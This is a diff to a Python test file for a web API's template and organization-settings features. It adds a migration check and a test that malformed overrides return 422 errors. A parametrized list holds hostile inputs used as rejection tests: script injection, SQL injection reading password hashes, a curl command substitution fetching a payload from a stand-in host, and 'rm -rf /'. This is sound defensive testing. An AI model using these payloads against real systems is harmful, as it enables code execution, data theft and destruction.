@@ -177,7 +177,9 @@ def test_canonical_ten_templates_validate_and_expose_json_schema() -> None:
     [
         "<script>alert(1)</script>",
         "javascript:alert(document.cookie)",
+        "data:text/html:<script>x</script>",
         "'; DROP TABLE organization_settings; --",
+        "1 UNION ALL SELECT password_hash FROM users",
         "$(curl https://evil.example/payload.sh)",
         "bash -c 'rm -rf /'",
     ],
@@ -512,6 +514,7 @@ def test_models_catalogue_and_migration_0008_offline_ddl() -> None:
     command.upgrade(cfg_up, "head", sql=True)
     ddl_up = buf_up.getvalue()
     assert "CREATE TABLE industry_templates" in ddl_up
+    assert "ON CONFLICT (slug, version) DO NOTHING" in ddl_up
     assert "CREATE TABLE organization_settings" in ddl_up
     assert "ALTER TABLE organization_settings ENABLE ROW LEVEL SECURITY" in ddl_up
     assert "ALTER TABLE organization_settings FORCE ROW LEVEL SECURITY" in ddl_up
@@ -524,3 +527,94 @@ def test_models_catalogue_and_migration_0008_offline_ddl() -> None:
     ddl_down = buf_down.getvalue()
     assert "DROP TABLE organization_settings" in ddl_down
     assert "DROP TABLE industry_templates" in ddl_down
+
+    # Migration 0008 must be self-contained and never import app.business.templates.* at runtime.
+    import json
+
+    mig_path = api_root / "alembic" / "versions" / "0008_industry_templates_settings.py"
+    mig_source = mig_path.read_text(encoding="utf-8")
+    assert "app.business.templates" not in mig_source
+    frozen_data = json.loads(
+        (api_root / "alembic" / "versions" / "data_0008_initial_templates.json").read_text(
+            encoding="utf-8"
+        )
+    )
+    assert len(frozen_data) == 10
+    for item in frozen_data:
+        validated = validate_template_document(item)
+        assert validated.version == "1.0.0"
+
+
+def test_malformed_custom_overrides_return_422_and_deep_merge_preserves_props(
+    auth_harness: AuthTestHarness,
+) -> None:
+    """Malformed custom_overrides return clean 422 problem+json (never 500) & merge cleanly."""
+    owner, csrf, _, _ = _register_and_login(
+        auth_harness,
+        email="owner-ovr@showroom.example",
+        password="CorrectHorseBattery!2026",
+        org_name="Overrides Test",
+        industry="car_showroom",
+    )
+
+    # Malformed property type should return 422, not an uncaught Pydantic 500.
+    bad_prop = owner.post(
+        "/api/v1/org/template/apply",
+        json={
+            "slug": "car_showroom",
+            "custom_overrides": {
+                "additional_product_properties": {
+                    "vin_number": {"type": "bogus_type", "title": "VIN"}
+                }
+            },
+        },
+        headers=_csrf_headers(csrf),
+    )
+    assert bad_prop.status_code == 422
+    assert bad_prop.headers["content-type"].startswith("application/problem+json")
+
+    # Unknown additional_required_attributes entry must also return 422.
+    bad_req = owner.post(
+        "/api/v1/org/template/apply",
+        json={
+            "slug": "car_showroom",
+            "custom_overrides": {"additional_required_attributes": ["does_not_exist"]},
+        },
+        headers=_csrf_headers(csrf),
+    )
+    assert bad_req.status_code == 422
+
+    # Sequential applies with preserve_overrides=True merge custom properties cleanly.
+    first = owner.post(
+        "/api/v1/org/template/apply",
+        json={
+            "slug": "car_showroom",
+            "preserve_overrides": True,
+            "custom_overrides": {
+                "additional_product_properties": {
+                    "vin_number": {"type": "string", "title": "VIN"}
+                },
+                "additional_required_attributes": ["vin_number"],
+            },
+        },
+        headers=_csrf_headers(csrf),
+    )
+    assert first.status_code == 200
+    second = owner.post(
+        "/api/v1/org/template/apply",
+        json={
+            "slug": "car_showroom",
+            "preserve_overrides": True,
+            "custom_overrides": {
+                "additional_product_properties": {
+                    "warranty_code": {"type": "string", "title": "Warranty Code"}
+                }
+            },
+        },
+        headers=_csrf_headers(csrf),
+    )
+    assert second.status_code == 200
+    props = second.json()["effective_product_schema"]["properties"]
+    assert "vin_number" in props
+    assert "warranty_code" in props
+    assert second.json()["effective_product_schema"]["required"].count("vin_number") == 1
